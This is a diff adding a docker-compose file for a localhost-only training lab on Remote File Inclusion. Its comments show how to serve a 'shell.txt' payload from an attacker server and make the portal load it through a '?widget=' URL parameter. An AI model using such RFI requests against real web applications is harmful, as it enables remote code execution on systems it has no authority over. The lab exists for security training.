@@ -1,0 +1,30 @@
+# Aegis Lab 01 — Remote File Inclusion (Aurora Portal)
+# Bound to 127.0.0.1 only. Never publish this lab on 0.0.0.0 or a public host.
+#
+# Default (attacker server on the host, Docker Desktop):
+#   python3 -m http.server 9099 --bind 127.0.0.1 --directory solution/payload
+#   http://127.0.0.1:8081/?widget=http://host.docker.internal:9099/shell.txt
+#
+# Or start the bundled attacker container and use http://attacker:9099/shell.txt:
+#   docker compose --profile attacker up -d
+services:
+  web:
+    build: .
+    ports:
+      - "127.0.0.1:8081:8080"
+    volumes:
+      - lab-storage:/app/storage
+    restart: unless-stopped
+
+  attacker:
+    image: python:3.12-alpine
+    profiles: ["attacker"]
+    command: ["python", "-m", "http.server", "9099", "--bind", "0.0.0.0", "--directory", "/payload"]
+    ports:
+      - "127.0.0.1:9099:9099"
+    volumes:
+      - ./solution/payload:/payload:ro
+    restart: unless-stopped
+
+volumes:
+  lab-storage:
